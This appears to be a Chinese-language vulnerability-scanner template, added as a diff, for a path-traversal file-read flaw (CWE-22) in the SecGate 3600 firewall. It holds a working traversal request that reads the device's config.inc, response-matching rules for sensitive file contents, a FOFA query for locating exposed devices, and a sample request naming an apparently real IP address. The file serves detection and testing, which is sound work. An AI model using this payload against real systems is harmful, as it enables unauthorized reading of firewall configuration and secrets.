@@ -1,0 +1,53 @@
+Id:
+VulnIde: 'vuln-Tss-0308-2'
+Name: '网神SecGate 3600防火墙 sys_export_conf_local_save 文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/?g=sys_export_conf_local_save&file_name=../../../..//secgate/webui/config.inc'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】fofa
+
+
+  title="网神SecGate 3600防火墙"
+
+  poc
+
+
+  GET /?g=sys_export_conf_local_save&file_name=../../../..//secgate/webui/config.inc HTTP/1.1
+  Host: 111.121.226.71:4433
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Accept-Encoding: gzip
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-4536）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
